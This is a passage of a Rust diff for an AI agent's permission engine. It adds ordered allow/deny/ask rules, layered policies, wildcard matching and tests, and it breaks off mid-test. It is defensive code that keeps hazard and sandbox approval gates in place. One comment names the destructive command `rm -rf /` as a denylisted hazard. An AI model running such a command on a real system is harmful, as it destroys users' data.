@@ -28,8 +28,10 @@ mod unified_permission;
 pub use taint::*;
 pub use unified_permission::*;
 
+use serde::{Deserialize, Serialize};
 use vikram_contracts::policy::{
-    ActionKind, Decision, PermissionPolicy, PermissionRequest, RuleOutcome,
+    ActionKind, Decision, PermissionPolicy as ContractsPermissionPolicy, PermissionRequest,
+    RuleOutcome,
 };
 use vikram_contracts::trust::Trust;
 use vikram_contracts::version::{ContractDecl, Versioned};
@@ -1358,6 +1360,9 @@ pub struct Policy {
     pub tool_permissions: HashMap<String, String>,
     /// The conventional posture for actions no rule decided, plus the operator's escape hatches.
     conventions: Conventions,
+    /// OpenCode-compatible ordered rules (`{action, resource, effect}`, last-match-wins). Checked
+    /// above the legacy rule tiers but below the mandatory floor, hard denies, and hazard gates.
+    ordered: OrderedPermissionPolicy,
 }
 
 impl Policy {
@@ -1368,6 +1373,7 @@ impl Policy {
             floor,
             tool_permissions: HashMap::new(),
             conventions: Conventions::default(),
+            ordered: OrderedPermissionPolicy::empty(),
         }
     }
 
@@ -1378,6 +1384,7 @@ impl Policy {
             floor,
             tool_permissions: HashMap::new(),
             conventions: Conventions::default(),
+            ordered: OrderedPermissionPolicy::empty(),
         }
     }
 
@@ -1388,7 +1395,30 @@ impl Policy {
             floor: MandatoryFloor::default(),
             tool_permissions: HashMap::new(),
             conventions: Conventions::default(),
+            ordered: OrderedPermissionPolicy::empty(),
         }
+    }
+
+    /// Attach ordered OpenCode-compatible permission rules.
+    ///
+    /// The rules are evaluated last-match-wins, with override/fallback layer semantics
+    /// encapsulated in [`OrderedPermissionPolicy`]. A matching rule decides the request; when no
+    /// rule matches, evaluation falls through to the existing rule tiers unchanged.
+    pub fn with_permission_rules(mut self, rules: impl IntoOrderedPermissionPolicy) -> Self {
+        self.ordered = rules.into_permission_policy();
+        self
+    }
+
+    /// Attach ordered rules composed from defaults / agent / session / saved layers.
+    pub fn with_permission_layers(mut self, layers: PermissionLayers) -> Self {
+        self.ordered = layers.policy();
+        self
+    }
+
+    /// Replace the ordered rule policy directly.
+    pub fn with_ordered_permission_policy(mut self, policy: OrderedPermissionPolicy) -> Self {
+        self.ordered = policy;
+        self
     }
 
     /// Attach the conventional posture and its escape hatches. A policy that never calls this
@@ -1559,14 +1589,13 @@ impl Policy {
         // `cargo *` prefix must not re-open `rm -rf /`, while an operator's own deny still wins.
         // The prompt carries no amendment on purpose — the one thing worth saving here is not a
         // rule.
-        if is_command_verb(&req.verb)
+        let hazard_decision = if is_command_verb(&req.verb)
             && let Some(hazard) = command_hazard(
                 &req.resource,
                 self.floor.workspace_root.as_deref(),
                 self.conventions.allow_push,
-            )
-        {
-            return (
+            ) {
+            Some((
                 Decision::RequireApproval {
                     reason: format!(
                         "`{}` matches the {} denylist; {}",
@@ -1575,21 +1604,76 @@ impl Policy {
                     amendment: None,
                 },
                 "command denylist",
-            );
-        }
+            ))
+        } else {
+            None
+        };
 
         // A sandbox grant widens OS-level isolation, so it is never covered by a saved allow rule
         // or a tool override: the command was allowed, the grant was not. Denies above still win,
         // the command denylist still names hazards first, and the amendment stays empty so an
         // approval cannot be saved as a rule that would cover every future escalation.
-        if let Some(grant) = &req.sandbox_grant {
-            return (
+        let sandbox_decision = req.sandbox_grant.as_ref().map(|grant| {
+            (
                 Decision::RequireApproval {
                     reason: format!("`{}` asks to widen the sandbox: {grant}", req.resource),
                     amendment: None,
                 },
                 "sandbox escalation",
-            );
+            )
+        });
+
+        // Ordered OpenCode-style rules sit above the legacy rule tiers but below the mandatory
+        // floor, every hard deny, and the hazard gates above. A matching `deny` always tightens
+        // (even a hazard prompt); `ask` and `allow` never bypass a hazard or sandbox prompt, and
+        // no match falls through to the existing evaluation unchanged.
+        if let Some(effect) = self.ordered.evaluate(&req.verb, &req.resource) {
+            match effect {
+                RuleEffect::Deny => {
+                    return (
+                        Decision::Deny {
+                            reason: format!(
+                                "`{}` on `{}` is denied by permission rule",
+                                req.verb, req.resource
+                            ),
+                        },
+                        "permission rule",
+                    );
+                }
+                RuleEffect::Ask => {
+                    if let Some((decision, tier)) = hazard_decision {
+                        return (decision, tier);
+                    }
+                    if let Some((decision, tier)) = sandbox_decision {
+                        return (decision, tier);
+                    }
+                    return (
+                        Decision::RequireApproval {
+                            reason: format!(
+                                "`{}` on `{}` requires approval by permission rule",
+                                req.verb, req.resource
+                            ),
+                            amendment: Some(vikram_contracts::amendment_for(&req)),
+                        },
+                        "permission rule",
+                    );
+                }
+                RuleEffect::Allow => {
+                    if let Some((decision, tier)) = hazard_decision {
+                        return (decision, tier);
+                    }
+                    if let Some((decision, tier)) = sandbox_decision {
+                        return (decision, tier);
+                    }
+                    return (Decision::Allow, "permission rule");
+                }
+            }
+        }
+        if let Some((decision, tier)) = hazard_decision {
+            return (decision, tier);
+        }
+        if let Some((decision, tier)) = sandbox_decision {
+            return (decision, tier);
         }
 
         // Overrides still outrank prompts and quiet allows, but never a deny.
@@ -1709,6 +1793,11 @@ impl Policy {
     /// a default that allows is not enough, the human has to have saved the shape.
     pub fn has_allow(&self, req: &PermissionRequest) -> bool {
         let req = self.normalize_request(req);
+        match self.ordered.evaluate(&req.verb, &req.resource) {
+            Some(RuleEffect::Allow) => return true,
+            Some(RuleEffect::Deny | RuleEffect::Ask) => return false,
+            None => {}
+        }
         if self.tool_override(&req.verb).is_some_and(|v| v == "allow") {
             return true;
         }
@@ -1824,7 +1913,7 @@ impl Versioned for Policy {
     }
 }
 
-impl PermissionPolicy for Policy {
+impl ContractsPermissionPolicy for Policy {
     fn contract(&self) -> ContractDecl {
         <Self as Versioned>::contract(self)
     }
@@ -1839,6 +1928,696 @@ impl PermissionPolicy for Policy {
 
     fn workspace_root(&self) -> Option<String> {
         self.floor.workspace_root.clone()
+    }
+}
+
+/// Ordered rule effect using OpenCode's wire spelling.
+#[derive(Clone, Copy, Debug, PartialEq, Eq, Hash, Serialize, Deserialize)]
+#[serde(rename_all = "snake_case")]
+pub enum RuleEffect {
+    #[serde(alias = "Allow", alias = "ALLOW", alias = "allowed", alias = "approve")]
+    Allow,
+    #[serde(alias = "Deny", alias = "DENY", alias = "denied", alias = "block")]
+    Deny,
+    #[serde(
+        alias = "Ask",
+        alias = "ASK",
+        alias = "prompt",
+        alias = "require_approval"
+    )]
+    Ask,
+}
+
+impl RuleEffect {
+    pub fn as_str(self) -> &'static str {
+        match self {
+            Self::Allow => "allow",
+            Self::Deny => "deny",
+            Self::Ask => "ask",
+        }
+    }
+
+    pub fn parse(raw: &str) -> Option<Self> {
+        let key = raw.trim().to_ascii_lowercase().replace(['-', ' '], "_");
+        match key.as_str() {
+            "allow" | "allowed" | "approve" | "approved" => Some(Self::Allow),
+            "deny" | "denied" | "block" | "blocked" | "reject" => Some(Self::Deny),
+            "ask" | "prompt" | "require_approval" | "requires_approval" => Some(Self::Ask),
+            _ => None,
+        }
+    }
+}
+
+impl std::str::FromStr for RuleEffect {
+    type Err = String;
+
+    fn from_str(value: &str) -> Result<Self, Self::Err> {
+        Self::parse(value).ok_or_else(|| format!("unknown permission effect `{value}`"))
+    }
+}
+
+/// OpenCode-compatible rule `{action, resource, effect}`.
+#[derive(Clone, Debug, PartialEq, Eq, Hash, Serialize, Deserialize)]
+pub struct PermissionRule {
+    #[serde(default = "default_rule_action", alias = "permission")]
+    pub action: String,
+    #[serde(default = "default_rule_resource", alias = "pattern")]
+    pub resource: String,
+    pub effect: RuleEffect,
+}
+
+fn default_rule_action() -> String {
+    "*".to_owned()
+}
+
+fn default_rule_resource() -> String {
+    "*".to_owned()
+}
+
+impl PermissionRule {
+    pub fn new(action: impl Into<String>, resource: impl Into<String>, effect: RuleEffect) -> Self {
+        Self {
+            action: action.into(),
+            resource: resource.into(),
+            effect,
+        }
+    }
+
+    pub fn allow(action: impl Into<String>, resource: impl Into<String>) -> Self {
+        Self::new(action, resource, RuleEffect::Allow)
+    }
+
+    pub fn deny(action: impl Into<String>, resource: impl Into<String>) -> Self {
+        Self::new(action, resource, RuleEffect::Deny)
+    }
+
+    pub fn ask(action: impl Into<String>, resource: impl Into<String>) -> Self {
+        Self::new(action, resource, RuleEffect::Ask)
+    }
+
+    pub fn matches(&self, action: &str, resource: &str) -> bool {
+        self.matches_with_options(action, resource, None)
+    }
+
+    pub fn matches_with_options(
+        &self,
+        action: &str,
+        resource: &str,
+        options: Option<&MatchOptions>,
+    ) -> bool {
+        self.matches_action(action, options) && self.matches_resource(action, resource, options)
+    }
+
+    pub fn matches_action(&self, action: &str, options: Option<&MatchOptions>) -> bool {
+        let canonical = canonical_action(action);
+        let explicit = canonical.is_some_and(|name| EXPLICIT_ALLOW_ACTIONS.contains(&name));
+        if self.effect == RuleEffect::Allow && explicit {
+            let names_it = self.action == action || canonical_action(&self.action) == canonical;
+            if !names_it {
+                return false;
+            }
+        }
+        let ignore_case = options
+            .and_then(|opts| opts.ignore_case)
+            .unwrap_or(cfg!(target_os = "windows"));
+        action_aliases(action)
+            .into_iter()
+            .any(|candidate| wildcard_match_with_options(candidate, &self.action, ignore_case))
+    }
+
+    pub fn matches_resource(
+        &self,
+        action: &str,
+        resource: &str,
+        options: Option<&MatchOptions>,
+    ) -> bool {
+        let ignore_case = ignores_case(action, Some(resource), options);
+        wildcard_match_with_options(resource, &self.resource, ignore_case)
+    }
+}
+
+pub const EXPLICIT_ALLOW_ACTIONS: &[&str] = &["artifact_publish"];
+
+const ACTION_ALIAS_GROUPS: &[&[&str]] = &[
+    &["read", "fs.read", "file.read", "read_file", "view"],
+    &[
+        "edit",
+        "write",
+        "fs.write",
+        "file.write",
+        "write_file",
+        "patch",
+        "apply_patch",
+    ],
+    &[
+        "bash",
+        "shell",
+        "shell.run",
+        "shell.exec",
+        "terminal.run",
+        "execute",
+        "exec",
+        "shell_exec",
+    ],
+    &["webfetch", "web_fetch", "web.fetch", "fetch"],
+    &["websearch", "web_search", "web.search", "search_web"],
+    &[
+        "external_directory",
+        "external-directory",
+        "external_dir",
+        "external-dir",
+    ],
+    &[
+        "artifact_publish",
+        "artifact.publish",
+        "artifact-publish",
+        "publish_artifact",
+    ],
+    &["task", "subagent", "subagent.spawn", "delegate"],
+    &["question", "ask_user", "ask.user"],
+    &["skill", "skills.list", "skill.create", "skill.read"],
+    &["todowrite", "todo.write", "todos.write"],
+    &["todoread", "todo.read", "todos.read"],
+];
+
+fn canonical_action(action: &str) -> Option<&'static str> {
+    let folded = action.trim().to_ascii_lowercase();
+    for group in ACTION_ALIAS_GROUPS {
+        if group.iter().any(|alias| *alias == folded) {
+            return Some(group[0]);
+        }
+    }
+    // Dotted tool families (`shell.run`, `shell.slow`, `fs.read`, …) inherit the canonical
+    // action of their first segment when that segment is a known action alias.
+    if let Some((prefix, _)) = folded.split_once('.') {
+        for group in ACTION_ALIAS_GROUPS {
+            if group.iter().any(|alias| *alias == prefix) {
+                return Some(group[0]);
+            }
+        }
+    }
+    None
+}
+
+fn action_aliases(action: &str) -> Vec<&str> {
+    let mut aliases = vec![action];
+    if let Some(canonical) = canonical_action(action) {
+        for group in ACTION_ALIAS_GROUPS {
+            if group[0] == canonical {
+                for alias in *group {
+                    if !aliases.contains(alias) {
+                        aliases.push(alias);
+                    }
+                }
+                break;
+            }
+        }
+    }
+    aliases
+}
+
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
+pub struct MatchOptions {
+    #[serde(default)]
+    pub ignore_case: Option<bool>,
+    #[serde(default)]
+    pub case_insensitive: Option<bool>,
+}
+
+pub type EvaluateOptions = MatchOptions;
+
+pub fn ignores_case(action: &str, resource: Option<&str>, options: Option<&MatchOptions>) -> bool {
+    if let Some(force) = options.and_then(|opts| opts.ignore_case) {
+        return force;
+    }
+    let canonical = canonical_action(action).unwrap_or(action);
+    let path_action = matches!(canonical, "read" | "edit" | "external_directory");
+    if !path_action {
+        return cfg!(target_os = "windows");
+    }
+    if let Some(resource) = resource {
+        if windows_style_path(resource) {
+            return true;
+        }
+        if let Some(colon) = resource.find(':')
+            && colon > 1
+        {
+            let prefix = &resource[..colon];
+            let rest = &resource[colon + 1..];
+            let prefixed =
+                prefix == "local" || prefix.starts_with("wrk_") || is_machine_like(prefix);
+            if prefixed && windows_style_path(rest) {
+                return true;
+            }
+            if prefix.starts_with("wrk_") {
+                return false;
+            }
+            if is_machine_like(prefix) && machine_rest(rest) {
+                return options
+                    .and_then(|opts| opts.case_insensitive)
+                    .unwrap_or(cfg!(any(target_os = "macos", target_os = "windows")));
+            }
+        }
+    }
+    if let Some(ci) = options.and_then(|opts| opts.case_insensitive) {
+        return ci;
+    }
+    cfg!(any(target_os = "macos", target_os = "windows"))
+}
+
+fn windows_style_path(resource: &str) -> bool {
+    let bytes = resource.as_bytes();
+    bytes.len() >= 3
+        && bytes[0].is_ascii_alphabetic()
+        && bytes[1] == b':'
+        && matches!(bytes[2], b'/' | b'\\')
+        || resource.starts_with("//")
+        || resource.starts_with("\\\\")
+}
+
+fn is_machine_like(prefix: &str) -> bool {
+    let len = prefix.len();
+    (2..=63).contains(&len)
+        && prefix
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.'))
+}
+
+fn machine_rest(rest: &str) -> bool {
+    (rest.starts_with('/') && !rest.starts_with("//"))
+        || rest.starts_with('~')
+        || windows_style_path(rest)
+        || rest.starts_with('\\')
+        || rest == "*"
+}
+
+pub fn wildcard_match(input: &str, pattern: &str) -> bool {
+    wildcard_match_with_options(input, pattern, cfg!(target_os = "windows"))
+}
+
+pub fn wildcard_match_with_options(input: &str, pattern: &str, ignore_case: bool) -> bool {
+    let mut normalized_input = input.replace('\\', "/");
+    let mut normalized_pattern = pattern.replace('\\', "/");
+    if ignore_case {
+        normalized_input = normalized_input.to_lowercase();
+        normalized_pattern = normalized_pattern.to_lowercase();
+    }
+    let optional_tail = normalized_pattern.ends_with(" *");
+    let main = if optional_tail {
+        &normalized_pattern[..normalized_pattern.len() - 2]
+    } else {
+        normalized_pattern.as_str()
+    };
+
+    #[derive(Clone, Copy)]
+    enum Token {
+        Star,
+        Any,
+        Literal(char),
+    }
+
+    let tokens: Vec<Token> = main
+        .chars()
+        .map(|c| match c {
+            '*' => Token::Star,
+            '?' => Token::Any,
+            other => Token::Literal(other),
+        })
+        .collect();
+    let chars: Vec<char> = normalized_input.chars().collect();
+    let len = chars.len();
+    let mut reachable = vec![false; len + 1];
+    reachable[0] = true;
+    for token in tokens {
+        let mut next = vec![false; len + 1];
+        match token {
+            Token::Literal(expected) => {
+                for i in 0..len {
+                    if reachable[i] && chars[i] == expected {
+                        next[i + 1] = true;
+                    }
+                }
+            }
+            Token::Any => {
+                for i in 0..len {
+                    if reachable[i] {
+                        next[i + 1] = true;
+                    }
+                }
+            }
+            Token::Star => {
+                let mut seen = false;
+                for (i, slot) in next.iter_mut().enumerate() {
+                    if reachable[i] {
+                        seen = true;
+                    }
+                    if seen {
+                        *slot = true;
+                    }
+                }
+            }
+        }
+        reachable = next;
+    }
+    for (i, matched) in reachable.into_iter().enumerate() {
+        if !matched {
+            continue;
+        }
+        if i == len || (optional_tail && chars[i] == ' ') {
+            return true;
+        }
+    }
+    false
+}
+
+pub fn is_universal_pattern(pattern: &str) -> bool {
+    let bytes = pattern.as_bytes();
+    let mut i = 0;
+    if i >= bytes.len() {
+        return false;
+    }
+    while i < bytes.len() && bytes[i] == b'*' {
+        i += 1;
+    }
+    if i == 0 {
+        return false;
+    }
+    if i == bytes.len() {
+        return true;
+    }
+    i + 2 == bytes.len() && bytes[i] == b' ' && bytes[i + 1] == b'*'
+}
+
+#[derive(Clone, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(transparent)]
+pub struct PermissionRules(pub Vec<PermissionRule>);
+
+impl PermissionRules {
+    pub fn new(rules: Vec<PermissionRule>) -> Self {
+        Self(rules)
+    }
+
+    pub fn from_rules(rules: impl IntoIterator<Item = PermissionRule>) -> Self {
+        Self(rules.into_iter().collect())
+    }
+
+    pub fn rules(&self) -> &[PermissionRule] {
+        &self.0
+    }
+
+    pub fn into_rules(self) -> Vec<PermissionRule> {
+        self.0
+    }
+
+    pub fn len(&self) -> usize {
+        self.0.len()
+    }
+
+    pub fn is_empty(&self) -> bool {
+        self.0.is_empty()
+    }
+
+    pub fn evaluate(&self, action: &str, resource: &str) -> Option<RuleEffect> {
+        self.evaluate_with_options(action, resource, &MatchOptions::default())
+    }
+
+    pub fn evaluate_with_options(
+        &self,
+        action: &str,
+        resource: &str,
+        options: &MatchOptions,
+    ) -> Option<RuleEffect> {
+        match_last(&self.0, action, resource, options).map(|rule| rule.effect)
+    }
+}
+
+impl IntoIterator for PermissionRules {
+    type Item = PermissionRule;
+    type IntoIter = std::vec::IntoIter<PermissionRule>;
+
+    fn into_iter(self) -> Self::IntoIter {
+        self.0.into_iter()
+    }
+}
+
+#[derive(Clone, Debug, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(tag = "kind", rename_all = "snake_case")]
+pub enum OrderedPermissionPolicy {
+    Rules {
+        rules: Vec<PermissionRule>,
+    },
+    Override {
+        base: Box<OrderedPermissionPolicy>,
+        next: Vec<PermissionRule>,
+    },
+    Fallback {
+        base: Box<OrderedPermissionPolicy>,
+        secondary: Box<OrderedPermissionPolicy>,
+    },
+}
+
+impl Default for OrderedPermissionPolicy {
+    fn default() -> Self {
+        Self::empty()
+    }
+}
+
+impl OrderedPermissionPolicy {
+    pub fn empty() -> Self {
+        Self::Rules { rules: Vec::new() }
+    }
+
+    pub fn from_rules(rules: impl IntoIterator<Item = PermissionRule>) -> Self {
+        let rules: Vec<PermissionRule> = rules.into_iter().collect();
+        if rules.is_empty() {
+            Self::empty()
+        } else {
+            Self::Rules { rules }
+        }
+    }
+
+    pub fn from_rule(rule: PermissionRule) -> Self {
+        Self::from_rules([rule])
+    }
+
+    pub fn is_empty(&self) -> bool {
+        matches!(self, Self::Rules { rules } if rules.is_empty())
+    }
+
+    pub fn with_override(self, rules: impl IntoIterator<Item = PermissionRule>) -> Self {
+        let next: Vec<PermissionRule> = rules.into_iter().collect();
+        if next.is_empty() {
+            return self;
+        }
+        match self {
+            Self::Rules { mut rules } => {
+                rules.extend(next);
+                Self::Rules { rules }
+            }
+            base => Self::Override {
+                base: Box::new(base),
+                next,
+            },
+        }
+    }
+
+    pub fn override_layers(layers: impl IntoIterator<Item = PermissionRules>) -> Self {
+        layers
+            .into_iter()
+            .fold(Self::empty(), |policy, layer| policy.with_override(layer.0))
+    }
+
+    pub fn fallback(base: Self, secondary: Self) -> Self {
+        if base.is_empty() {
+            return secondary;
+        }
+        if secondary.is_empty() {
+            return base;
+        }
+        Self::Fallback {
+            base: Box::new(base),
+            secondary: Box::new(secondary),
+        }
+    }
+
+    pub fn evaluate(&self, action: &str, resource: &str) -> Option<RuleEffect> {
+        self.evaluate_with_options(action, resource, &MatchOptions::default())
+    }
+
+    pub fn evaluate_rule(
+        &self,
+        action: &str,
+        resource: &str,
+        options: &MatchOptions,
+    ) -> Option<PermissionRule> {
+        match self {
+            Self::Rules { rules } => match_last(rules, action, resource, options),
+            Self::Override { base, next } => match_last(next, action, resource, options)
+                .or_else(|| base.evaluate_rule(action, resource, options)),
+            Self::Fallback { base, secondary } => {
+                let primary = base.evaluate_rule(action, resource, options);
+                if let Some(rule) = &primary
+                    && rule.effect != RuleEffect::Ask
+                {
+                    return primary;
+                }
+                secondary
+                    .evaluate_rule(action, resource, options)
+                    .or(primary)
+            }
+        }
+    }
+
+    pub fn evaluate_with_options(
+        &self,
+        action: &str,
+        resource: &str,
+        options: &MatchOptions,
+    ) -> Option<RuleEffect> {
+        self.evaluate_rule(action, resource, options)
+            .map(|rule| rule.effect)
+    }
+
+    pub fn evaluate_or_ask(&self, action: &str, resource: &str) -> RuleEffect {
+        self.evaluate(action, resource).unwrap_or(RuleEffect::Ask)
+    }
+
+    pub fn evaluate_all<S: AsRef<str>>(&self, action: &str, resources: &[S]) -> RuleEffect {
+        let mut saw_ask = false;
+        for resource in resources {
+            match self.evaluate(action, resource.as_ref()) {
+                Some(RuleEffect::Deny) => return RuleEffect::Deny,
+                Some(RuleEffect::Ask) | None => saw_ask = true,
+                Some(RuleEffect::Allow) => {}
+            }
+        }
+        if saw_ask {
+            RuleEffect::Ask
+        } else {
+            RuleEffect::Allow
+        }
+    }
+}
+
+fn match_last(
+    rules: &[PermissionRule],
+    action: &str,
+    resource: &str,
+    options: &MatchOptions,
+) -> Option<PermissionRule> {
+    rules
+        .iter()
+        .rev()
+        .find(|rule| rule.matches_with_options(action, resource, Some(options)))
+        .cloned()
+}
+
+#[derive(Clone, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
+pub struct PermissionLayers {
+    #[serde(default)]
+    pub defaults: Vec<PermissionRule>,
+    #[serde(default)]
+    pub agent: Vec<PermissionRule>,
+    #[serde(default)]
+    pub session: Vec<PermissionRule>,
+    #[serde(default)]
+    pub saved: Vec<PermissionRule>,
+}
+
+impl PermissionLayers {
+    pub fn new() -> Self {
+        Self::default()
+    }
+
+    pub fn with_defaults(mut self, rules: impl IntoIterator<Item = PermissionRule>) -> Self {
+        self.defaults = rules.into_iter().collect();
+        self
+    }
+
+    pub fn with_agent(mut self, rules: impl IntoIterator<Item = PermissionRule>) -> Self {
+        self.agent = rules.into_iter().collect();
+        self
+    }
+
+    pub fn with_session(mut self, rules: impl IntoIterator<Item = PermissionRule>) -> Self {
+        self.session = rules.into_iter().collect();
+        self
+    }
+
+    pub fn with_saved(mut self, rules: impl IntoIterator<Item = PermissionRule>) -> Self {
+        self.saved = rules.into_iter().collect();
+        self
+    }
+
+    pub fn policy(&self) -> OrderedPermissionPolicy {
+        let base = OrderedPermissionPolicy::from_rules(self.defaults.clone())
+            .with_override(self.agent.clone())
+            .with_override(self.session.clone());
+        if self.saved.is_empty() {
+            base
+        } else {
+            OrderedPermissionPolicy::fallback(
+                base,
+                OrderedPermissionPolicy::from_rules(self.saved.clone()),
+            )
+        }
+    }
+
+    pub fn ordered_policy(&self) -> OrderedPermissionPolicy {
+        OrderedPermissionPolicy::from_rules(self.defaults.clone())
+            .with_override(self.agent.clone())
+            .with_override(self.session.clone())
+            .with_override(self.saved.clone())
+    }
+
+    pub fn evaluate(&self, action: &str, resource: &str) -> Option<RuleEffect> {
+        self.policy().evaluate(action, resource)
+    }
+}
+
+pub trait IntoOrderedPermissionPolicy {
+    fn into_permission_policy(self) -> OrderedPermissionPolicy;
+}
+
+impl IntoOrderedPermissionPolicy for OrderedPermissionPolicy {
+    fn into_permission_policy(self) -> OrderedPermissionPolicy {
+        self
+    }
+}
+
+impl IntoOrderedPermissionPolicy for PermissionRules {
+    fn into_permission_policy(self) -> OrderedPermissionPolicy {
+        OrderedPermissionPolicy::from_rules(self.0)
+    }
+}
+
+impl IntoOrderedPermissionPolicy for Vec<PermissionRule> {
+    fn into_permission_policy(self) -> OrderedPermissionPolicy {
+        OrderedPermissionPolicy::from_rules(self)
+    }
+}
+
+impl IntoOrderedPermissionPolicy for PermissionRule {
+    fn into_permission_policy(self) -> OrderedPermissionPolicy {
+        OrderedPermissionPolicy::from_rule(self)
+    }
+}
+
+impl IntoOrderedPermissionPolicy for &[PermissionRule] {
+    fn into_permission_policy(self) -> OrderedPermissionPolicy {
+        OrderedPermissionPolicy::from_rules(self.iter().cloned())
+    }
+}
+
+impl<const N: usize> IntoOrderedPermissionPolicy for [PermissionRule; N] {
+    fn into_permission_policy(self) -> OrderedPermissionPolicy {
+        OrderedPermissionPolicy::from_rules(self)
+    }
+}
+
+impl IntoOrderedPermissionPolicy for PermissionLayers {
+    fn into_permission_policy(self) -> OrderedPermissionPolicy {
+        self.policy()
     }
 }
 
@@ -2174,7 +2953,7 @@ mod tests {
     #[test]
     fn policy_declares_the_contract_the_kernel_checks() {
         let policy = Policy::empty();
-        let decl = <Policy as PermissionPolicy>::contract(&policy);
+        let decl = <Policy as ContractsPermissionPolicy>::contract(&policy);
         assert_eq!(decl.id, POLICY_EVALUATOR);
         assert!(decl.satisfied_by(vikram_contracts::HOST_CONTRACT).is_ok());
     }
@@ -3716,7 +4495,10 @@ mod tests {
 
         let write_req = fs_write("/work/summary.md", Trust::Model);
         // Clean run: consequential write is Allowed by standing rule.
-        assert_eq!(policy.evaluate_with_taint(&write_req, &taint), Decision::Allow);
+        assert_eq!(
+            policy.evaluate_with_taint(&write_req, &taint),
+            Decision::Allow
+        );
 
         // External web fetch marks run as tainted and records cited URLs.
         taint.observe_tool_output(
@@ -3766,6 +4548,490 @@ mod tests {
             SideEffect::None,
             Trust::Model,
         );
-        assert_eq!(policy.evaluate_with_taint(&read_req, &taint), Decision::Allow);
+        assert_eq!(
+            policy.evaluate_with_taint(&read_req, &taint),
+            Decision::Allow
+        );
+    }
+
+    // ---------------------------------------------------------------------------
+    // Ordered OpenCode-compatible permission rules
+    // ---------------------------------------------------------------------------
+
+    #[test]
+    fn rule_effect_and_rule_serde_accept_opencode_forms_and_aliases() {
+        let rule: PermissionRule =
+            serde_json::from_str(r#"{"action":"bash","resource":"git *","effect":"allow"}"#)
+                .unwrap();
+        assert_eq!(rule, PermissionRule::allow("bash", "git *"));
+
+        let aliased: PermissionRule =
+            serde_json::from_str(r#"{"permission":"read","pattern":"src/**","effect":"Deny"}"#)
+                .unwrap();
+        assert_eq!(aliased, PermissionRule::deny("read", "src/**"));
+
+        let encoded = serde_json::to_value(PermissionRule::ask("edit", "/home/*")).unwrap();
+        assert_eq!(encoded["action"], "edit");
+        assert_eq!(encoded["resource"], "/home/*");
+        assert_eq!(encoded["effect"], "ask");
+
+        assert_eq!(RuleEffect::parse("ALLOW"), Some(RuleEffect::Allow));
+        assert_eq!(RuleEffect::parse("block"), Some(RuleEffect::Deny));
+        assert_eq!(RuleEffect::parse("require-approval"), Some(RuleEffect::Ask));
+        assert_eq!(RuleEffect::parse("maybe"), None);
+        assert_eq!("ask".parse::<RuleEffect>().unwrap(), RuleEffect::Ask);
+        assert!("bogus".parse::<RuleEffect>().is_err());
+    }
+
+    #[test]
+    fn wildcard_matching_matches_opencode_semantics() {
+        assert!(wildcard_match("anything", "*"));
+        assert!(wildcard_match("git status", "git *"));
+        assert!(wildcard_match("bash", "bash *"));
+        assert!(!wildcard_match("bashful", "bash *"));
+        assert!(wildcard_match("bash -lc 'make'", "bash *"));
+        assert!(wildcard_match("a\nb", "a*b"), "dotall-style match");
+        assert!(wildcard_match("file1.rs", "file?.rs"));
+        assert!(!wildcard_match("file10.rs", "file?.rs"));
+        assert!(wildcard_match("a+b(c)[d]", "a+b(c)[d]"));
+        assert!(!wildcard_match("aabbc", "a+b(c)"));
+
+        assert!(wildcard_match_with_options(
+            "C:\\Work\\File.RS",
+            "c:/work/*.rs",
+            true
+        ));
+        assert!(!wildcard_match_with_options(
+            "C:\\Work\\File.RS",
+            "c:/work/*.rs",
+            false
+        ));
+
+        assert!(is_universal_pattern("*"));
+        assert!(is_universal_pattern("***"));
+        assert!(is_universal_pattern("* *"));
+        assert!(!is_universal_pattern("a*"));
+        assert!(!is_universal_pattern("* a"));
+        assert!(!is_universal_pattern(""));
+    }
+
+    #[test]
+    fn path_case_sensitivity_follows_opencode_rules() {
+        assert!(ignores_case("edit", Some("C:/Work/File"), None));
+        assert!(ignores_case("read", Some("//server/share"), None));
+        assert!(!ignores_case("edit", Some("wrk_abc:/Work/File"), None));
+        assert!(!ignores_case(
+            "read",
+            Some("/home/user"),
+            Some(&MatchOptions {
+                ignore_case: Some(false),
+                case_insensitive: None,
+            })
+        ));
+        assert!(ignores_case(
+            "bash",
+            None,
+            Some(&MatchOptions {
+                ignore_case: Some(true),
+                case_insensitive: None,
+            })
+        ));
+    }
+
+    #[test]
+    fn ordered_rules_are_last_match_wins_across_actions_and_resources() {
+        let rules = PermissionRules::from_rules([
+            PermissionRule::allow("bash", "git *"),
+            PermissionRule::deny("bash", "*"),
+        ]);
+        assert_eq!(rules.evaluate("bash", "git status"), Some(RuleEffect::Deny));
+
+        let rules = PermissionRules::from_rules([
+            PermissionRule::deny("bash", "*"),
+            PermissionRule::allow("bash", "git *"),
+        ]);
+        assert_eq!(
+            rules.evaluate("bash", "git status"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(rules.evaluate("bash", "make"), Some(RuleEffect::Deny));
+
+        // Vikram tool verbs resolve through action aliases and dotted families.
+        let aliased = PermissionRules::from_rules([
+            PermissionRule::allow("bash", "cargo *"),
+            PermissionRule::allow("edit", "src/**"),
+            PermissionRule::allow("read", "docs/**"),
+            PermissionRule::allow("web.*", "https://docs.rs/*"),
+        ]);
+        assert_eq!(
+            aliased.evaluate("shell.run", "cargo test"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(
+            aliased.evaluate("shell.echo", "cargo test"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(
+            aliased.evaluate("fs.write", "src/lib.rs"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(
+            aliased.evaluate("fs.read", "docs/a.md"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(
+            aliased.evaluate("web.fetch", "https://docs.rs/serde"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(aliased.evaluate("shell.run", "make"), None);
+    }
+
+    #[test]
+    fn explicit_actions_need_an_allow_rule_that_names_them() {
+        let blanket = PermissionRules::from_rules([PermissionRule::allow("*", "*")]);
+        assert_eq!(
+            blanket.evaluate("bash", "cargo test"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(blanket.evaluate("artifact_publish", "dist/pkg"), None);
+
+        let named = PermissionRules::from_rules([PermissionRule::allow("artifact_publish", "*")]);
+        assert_eq!(
+            named.evaluate("artifact_publish", "dist/pkg"),
